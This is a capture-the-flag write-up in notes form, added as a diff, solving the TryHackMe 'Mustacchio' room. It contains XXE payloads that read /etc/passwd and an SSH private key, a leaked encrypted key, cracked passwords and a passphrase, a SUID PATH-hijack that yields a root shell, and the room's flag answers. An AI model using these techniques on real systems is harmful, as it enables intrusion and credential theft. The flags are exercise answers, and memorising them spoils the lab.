@@ -1,0 +1,207 @@
+https://tryhackme.com/room/mustacchio
+
+Machine IP: 10.146.149.206
+
+Attack Machine: Kali VM on host machine with OpenVPN profile
+
+# commands
+## comments
+------------------------------------------------------------------------------------------------
+# nmap -A -T5 10.146.149.206
+
+## PORT   STATE SERVICE VERSION
+## 22/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.10 (Ubuntu Linux; protocol 2.0)
+## | ssh-hostkey: 
+## |   2048 58:1b:0c:0f:fa:cf:05:be:4c:c0:7a:f1:f1:88:61:1c (RSA)
+## |   256 3c:fc:e8:a3:7e:03:9a:30:2c:77:e0:0a:1c:e4:52:e6 (ECDSA)
+## |_  256 9d:59:c6:c7:79:c5:54:c4:1d:aa:e4:d1:84:71:01:92 (ED25519)
+## 80/tcp open  http    Apache httpd 2.4.18 ((Ubuntu))
+## |_http-title: Mustacchio | Home
+## | http-robots.txt: 1 disallowed entry 
+## |_/
+## |_http-server-header: Apache/2.4.18 (Ubuntu)
+
+Q: What is the user flag?
+A: 62d77a4d5f97d47c5aa38b3b2651b831
+
+# gobuster dir --wordlist /usr/share/wordlists/dirb/common.txt --url http://10.146.149.206
+
+## Important finds:
+## robots.txt           (Status: 200) [Size: 28]
+## custom               (Status: 301) [Size: 317] [--> http://10.146.149.206/custom/]
+
+## http://10.146.149.206/robots.txt
+## User-agent: *
+## Disallow: /
+
+## Nothing crazy in there, let's try custom directory.
+
+## http://10.146.149.206/custom/js/
+## Download the users.bak file
+
+# file users.bak
+## users.bak: SQLite 3.x database, last written using SQLite version 3034001, file counter 2, database pages 2, cookie 0x1, schema 4, UTF-8, version-valid-for 2
+
+# sqlite3 users.bak
+# .tables
+## users
+# select * from users;
+## ╭──────────┬──────────────────────────────────────────╮
+## │ username │                 password                 │
+## ╞══════════╪══════════════════════════════════════════╡
+## │ admin    │ 1868e36a6d2b17d4c2745f1659433a54d4bc5f4b │
+## ╰──────────┴──────────────────────────────────────────╯
+
+## Looks like a sha-1 hash, let's run it through crackstation
+## bulldog19
+
+## so looks like we have a username/password of admin:bulldog19, let's try sshing in.
+
+## Nope, and there doesn't appear to be any other place to use it.
+
+## Maybe we're missing some hidden port or something, let's do a more in depth nmap.
+# nmap -sS -p- 10.146.149.206
+## PORT     STATE SERVICE
+## 22/tcp   open  ssh
+## 80/tcp   open  http
+## 8765/tcp open  ultraseek-http
+
+## Say less, 8765 is an ultraseek-http port, let's check it out.
+## It's an admin login, nice.
+
+## Time to inspect the page and check out home.php.
+
+## <!DOCTYPE html>
+## <html lang="en">
+## <head>
+##     <meta charset="UTF-8">
+##     <meta http-equiv="X-UA-Compatible" content="IE=edge">
+##     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+##     <title>Mustacchio | Admin Page</title>
+##     <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.0-beta3/dist/css/bootstrap.min.css" rel="stylesheet" integrity="sha384-eOJMYsd53ii+scO/bJGFsiCZc+5NDVN2yr8+0RDqr0Ql0h+rP48ckxlpbzKgwra6" crossorigin="anonymous">
+##     <link rel="stylesheet" href="assets/css/home.css">
+##     <script type="text/javascript">
+##       //document.cookie = "Example=/auth/dontforget.bak"; 
+##       function checktarea() {
+##       let tbox = document.getElementById("box").value;
+##       if (tbox == null || tbox.length == 0) {
+##         alert("Insert XML Code!")
+##       }
+##   }
+## </script>
+## </head>
+## <body>
+## 
+##     <!-- Barry, you can now SSH in using your key!-->
+## 
+##     <img id="folhas" src="assets/imgs/pexels-alexander-tiupa-192136.jpg" alt="">
+## 
+##     <nav class="position-fixed top-0 w-100 m-auto ">
+##         <ul class="d-flex flex-row align-items-center justify-content-between h-100">
+##             <li>AdminPanel</li>
+##             <li class="mt-auto mb-auto"><a href="auth/logout.php">Logout</a></li>
+##         </ul>
+##     </nav>
+## 
+##     <section id="add-comment" class="container-fluid d-flex flex-column align-items-center justify-content-center">
+##         <h3>Add a comment on the website.</h3>
+## 
+##         <form action="" method="post" class="container d-flex flex-column align-items-center justify-content-center">
+##             <textarea id="box" name="xml" rows="10" cols="50"></textarea><br/>
+##             <input type="submit" id="sub" onclick="checktarea()" value="Submit"/>
+##         </form>
+##             </section>
+## 
+## 
+## 
+## <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.0-beta3/dist/js/bootstrap.bundle.min.js" integrity="sha384-JEW9xMcG8R+pH31jmWH6WWP0WintQrMb4s7ZOdauHnUtxwoG2vI5DkLtS3qm9Ekf" crossorigin="anonymous"></script>
+## </body>
+## </html>
+
+
+## Alright, so from all of this, there seems to be a user named Barry that can ssh into this box.
+## It also appears as though we need to use XML code and then submit that.
+## This seems like a perfect opportunity for XXE.
+
+## In the comment box:
+# <?xml version="1.0" encoding="UTF-8"?>
+# <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+# <root>
+#   <name>&xxe;</name>
+# </root>
+
+## barry:x:1003:1003::/home/barry:/bin/bash
+## Yeah, let's grab his private key.
+# <?xml version="1.0" encoding="UTF-8"?>
+# <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///home/barry/.ssh/id_rsa"> ]>
+# <root>
+#   <name>&xxe;</name>
+# </root>
+
+## Name: -----BEGIN RSA PRIVATE KEY----- Proc-Type: 4,ENCRYPTED DEK-Info: AES-128-CBC,D137279D69A43E71BB7FCB87FC61D25E jqDJP+blUr+xMlASYB9t4gFyMl9VugHQJAylGZE6J/b1nG57eGYOM8wdZvVMGrfN bNJVZXj6VluZMr9uEX8Y4vC2bt2KCBiFg224B61z4XJoiWQ35G/bXs1ZGxXoNIMU MZdJ7DH1k226qQMtm4q96MZKEQ5ZFa032SohtfDPsoim/7dNapEOujRmw+ruBE65 l2f9wZCfDaEZvxCSyQFDJjBXm07mqfSJ3d59dwhrG9duruu1/alUUvI/jM8bOS2D Wfyf3nkYXWyD4SPCSTKcy4U9YW26LG7KMFLcWcG0D3l6l1DwyeUBZmc8UAuQFH7E NsNswVykkr3gswl2BMTqGz1bw/1gOdCj3Byc1LJ6mRWXfD3HSmWcc/8bHfdvVSgQ ul7A8ROlzvri7/WHlcIA1SfcrFaUj8vfXi53fip9gBbLf6syOo0zDJ4Vvw3ycOie TH6b6mGFexRiSaE/u3r54vZzL0KHgXtapzb4gDl/yQJo3wqD1FfY7AC12eUc9NdC rcvG8XcDg+oBQokDnGVSnGmmvmPxIsVTT3027ykzwei3WVlagMBCOO/ekoYeNWlX bhl1qTtQ6uC1kHjyTHUKNZVB78eDSankoERLyfcda49k/exHZYTmmKKcdjNQ+KNk 4cpvlG9Qp5Fh7uFCDWohE/qELpRKZ4/k6HiA4FS13D59JlvLCKQ6IwOfIRnstYB8 7+YoMkPWHvKjmS/vMX+elcZcvh47KNdNl4kQx65BSTmrUSK8GgGnqIJu2/G1fBk+ T+gWceS51WrxIJuimmjwuFD3S2XZaVXJSdK7ivD3E8KfWjgMx0zXFu4McnCfAWki ahYmead6WiWHtM98G/hQ6K6yPDO7GDh7BZuMgpND/LbS+vpBPRzXotClXH6Q99I7 LIuQCN5hCb8ZHFD06A+F2aZNpg0G7FsyTwTnACtZLZ61GdxhNi+3tjOVDGQkPVUs pkh9gqv5+mdZ6LVEqQ31eW2zdtCUfUu4WSzr+AndHPa2lqt90P+wH2iSd4bMSsxg laXPXdcVJxmwTs+Kl56fRomKD9YdPtD4Uvyr53Ch7CiiJNsFJg4lY2s7WiAlxx9o vpJLGMtpzhg8AXJFVAtwaRAFPxn54y1FITXX6tivk62yDRjPsXfzwbMNsvGFgvQK DZkaeK+bBjXrmuqD4EB9K540RuO6d7kiwKNnTVgTspWlVCebMfLIi76SKtxLVpnF 6aak2iJkMIQ9I0bukDOLXMOAoEamlKJT5g+wZCC5aUI6cZG0Mv0XKbSX2DTmhyUF ckQU/dcZcx9UXoIFhx7DesqroBTR6fEBlqsn7OPlSFj0lAHHCgIsxPawmlvSm3bs 7bdofhlZBjXYdIlZgBAqdq5jBJU8GtFcGyph9cb3f+C3nkmeDZJGRJwxUYeUS9Of 1dVkfWUhH2x9apWRV8pJM/ByDd0kNWa/c//MrGM0+DKkHoAZKfDl3sC0gdRB7kUQ +Z87nFImxw95dxVvoZXZvoMSb7Ovf27AUhUeeU8ctWselKRmPw56+xhObBoAbRIn 7mxN/N5LlosTefJnlhdIhIDTDMsEwjACA+q686+bREd+drajgk6R9eKgSME7geVD -----END RSA PRIVATE KEY-----
+
+## Copy that bad boy into a file on your kali machine and log in.
+# ssh barry@10.146.149.206 -i barry
+## Needs a passphrase, let's get that first.
+
+# ssh2john barry > barry.hash
+# john --wordlist=/usr/share/wordlists/rockyou.txt barry.hash
+## urieljames
+
+# ssh barry@10.146.149.206 -i barry
+# urieljames
+# cat user.txt
+## 62d77a4d5f97d47c5aa38b3b2651b831
+
+Q:  What is the root flag?
+A: 3223581420d906c4dd1a5f9b530393a5
+
+## If you check the other user's home folder, you'll see the file we'll probably need to use, but going to pretend I didn't see it so I can
+## get some practice with using SUID stuff.
+
+# find / -perm -4000 -type f 2>/dev/null
+## /usr/lib/x86_64-linux-gnu/lxc/lxc-user-nic
+## /usr/lib/eject/dmcrypt-get-device
+## /usr/lib/policykit-1/polkit-agent-helper-1
+## /usr/lib/snapd/snap-confine
+## /usr/lib/openssh/ssh-keysign
+## /usr/lib/dbus-1.0/dbus-daemon-launch-helper
+## /usr/bin/passwd
+## /usr/bin/pkexec
+## /usr/bin/chfn
+## /usr/bin/newgrp
+## /usr/bin/at
+## /usr/bin/chsh
+## /usr/bin/newgidmap
+## /usr/bin/sudo
+## /usr/bin/newuidmap
+## /usr/bin/gpasswd
+## /home/joe/live_log
+## /bin/ping
+## /bin/ping6
+## /bin/umount
+## /bin/mount
+## /bin/fusermount
+## /bin/su
+
+## /home/joe/live_log seems interesting.
+
+# strings /home/joe/live_log
+## strings /home/joe/live_log
+
+## We want to look for a command being called that is hopefully not in that SUID list.
+## tail -f /var/log/nginx/access.log
+## Bingo
+
+# cd /tmp
+# echo '#!/bin/bash' > tail
+# echo '/bin/bash -p' >> tail
+# chmod +x tail
+# export PATH=/tmp:$PATH
+# /home/joe/live_log
+# whoami
+## root
+
+## NICE
+
+# cat /root/root.txt
